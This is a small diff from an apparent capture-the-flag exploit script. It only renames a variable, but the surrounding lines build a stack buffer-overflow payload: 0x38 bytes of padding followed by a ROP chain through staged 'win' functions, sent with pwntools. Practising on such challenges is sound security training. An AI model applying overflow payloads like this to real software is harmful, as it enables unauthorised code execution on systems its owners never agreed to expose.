@@ -12,9 +12,9 @@ rop.win_stage_3(3)
 rop.win_stage_4(4)
 rop.win_stage_5(5)
 
-buff_addr = 0x38
+padding = 0x38
 
-PAYLOAD = b'A'*buff_addr + rop.chain()
+PAYLOAD = b'A'*padding + rop.chain()
 
 io.sendline(PAYLOAD)
 
